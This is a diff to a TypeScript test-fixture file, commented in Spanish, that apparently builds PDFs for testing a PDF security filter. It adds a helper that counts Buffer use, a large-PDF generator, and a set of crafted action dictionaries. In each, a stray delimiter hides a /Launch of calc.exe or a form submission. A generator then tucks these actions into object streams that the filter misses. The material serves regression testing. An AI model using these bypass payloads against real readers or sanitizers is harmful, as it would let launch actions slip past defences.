@@ -532,3 +532,77 @@ export function shiftedXrefPdf(): Buffer {
   const text = plainPdf().toString('latin1');
   return Buffer.from(text.replace(/(\d{10}) 00000 n/g, (_m, off: string) => `${String(Number(off) + 3).padStart(10, '0')} 00000 n`), 'latin1');
 }
+
+/**
+ * Cómo usa una función el `Buffer` de un archivo, sin medir el reloj: cuántas búsquedas (`indexOf`, `lastIndexOf`)
+ * hace sobre él y el texto más largo que saca de él (`toString`), también desde una vista del mismo archivo.
+ */
+export function observeBufferUse<T>(content: Buffer, fn: () => T): { result: T; searches: number; largestText: number } {
+  const proto = Buffer.prototype as unknown as Record<string, (...args: unknown[]) => unknown>;
+  const original = { indexOf: proto.indexOf, lastIndexOf: proto.lastIndexOf, toString: proto.toString };
+  let searches = 0;
+  let largestText = 0;
+  const sameFile = (self: unknown) => (self as Buffer).buffer === content.buffer;
+  proto.indexOf = function (this: Buffer, ...args: unknown[]) {
+    if (sameFile(this)) searches++;
+    return original.indexOf.apply(this, args);
+  };
+  proto.lastIndexOf = function (this: Buffer, ...args: unknown[]) {
+    if (sameFile(this)) searches++;
+    return original.lastIndexOf.apply(this, args);
+  };
+  proto.toString = function (this: Buffer, ...args: unknown[]) {
+    const text = original.toString.apply(this, args) as string;
+    if (sameFile(this)) largestText = Math.max(largestText, text.length);
+    return text;
+  };
+  try {
+    return { result: fn(), searches, largestText };
+  } finally {
+    Object.assign(proto, original);
+  }
+}
+
+/** El PDF de U3 del revisor: miles de objetos con diccionarios de 16 claves. */
+export function manyKeysPdf(objects: number, keys = 16): Buffer {
+  const body = `<< ${Array.from({ length: keys }, (_, k) => `/K${k} ${k}`).join(' ')} >>`;
+  const parts = ['%PDF-1.7\n1 0 obj\n<< /Type /Catalog /Pages 2 0 R >>\nendobj\n2 0 obj\n<< /Type /Pages /Kids [] /Count 0 >>\nendobj\n'];
+  for (let i = 0; i < objects; i++) parts.push(`${i + 3} 0 obj\n${body}\nendobj\n`);
+  parts.push('trailer\n<< /Root 1 0 R >>\n%%EOF\n');
+  return Buffer.from(parts.join(''), 'latin1');
+}
+
+/** U1: una llave (u otro símbolo suelto) que pdf.js toma como el valor de `/Z`, y después un `/S /Launch` que gana. */
+export const LOOSE_DELIMITER_ACTIONS = {
+  brace: '<< /S /GoTo /D [3 0 R /Fit] /Z { /S /Launch /F (calc.exe) >>',
+  closeBrace: '<< /S /GoTo /D [3 0 R /Fit] /Z } /S /Launch /F (calc.exe) >>',
+  paren: '<< /S /GoTo /D [3 0 R /Fit] /Z ) /S /Launch /F (calc.exe) >>',
+  angle: '<< /S /GoTo /D [3 0 R /Fit] /Z > /S /Launch /F (calc.exe) >>',
+  bracket: '<< /S /GoTo /D [3 0 R /Fit] /Z ] /S /Launch /F (calc.exe) >>',
+  submit: '<< /S /GoTo /D [3 0 R /Fit] /Z { /S /SubmitForm /F << /FS /URL /F (http://example.com/x) >> >>',
+} as const;
+
+/** Un documento con todo en un flujo de objetos (la barrera no lo ve): la acción va como `/OpenAction` o en un marcador. */
+export function looseDelimiterPdf(action: string, place: 'openaction' | 'outline'): Buffer {
+  const pages: Array<[number, string]> = [
+    [2, '<< /Type /Pages /Kids [3 0 R] /Count 1 >>'],
+    [3, '<< /Type /Page /Parent 2 0 R /MediaBox [0 0 200 200] >>'],
+  ];
+  const objs: Array<[number, string]> =
+    place === 'openaction'
+      ? [[1, `<< /Type /Catalog /Pages 2 0 R /OpenAction ${action} >>`], ...pages]
+      : [
+          [1, '<< /Type /Catalog /Pages 2 0 R /Outlines 4 0 R >>'],
+          ...pages,
+          [4, '<< /Type /Outlines /First 5 0 R /Last 5 0 R /Count 1 >>'],
+          [5, `<< /Title (Abrir) /Parent 4 0 R /A ${action} >>`],
+        ];
+  let header = '';
+  let body = '';
+  objs.forEach(([n, text]) => {
+    header += `${n} ${body.length} `;
+    body += `${text}\n`;
+  });
+  header += '\n';
+  return reviewerObjectStreamPdf({ top: [], content: header + body, first: header.length, n: objs.length, entries: objs.map(([n], i) => [n, i]) });
+}
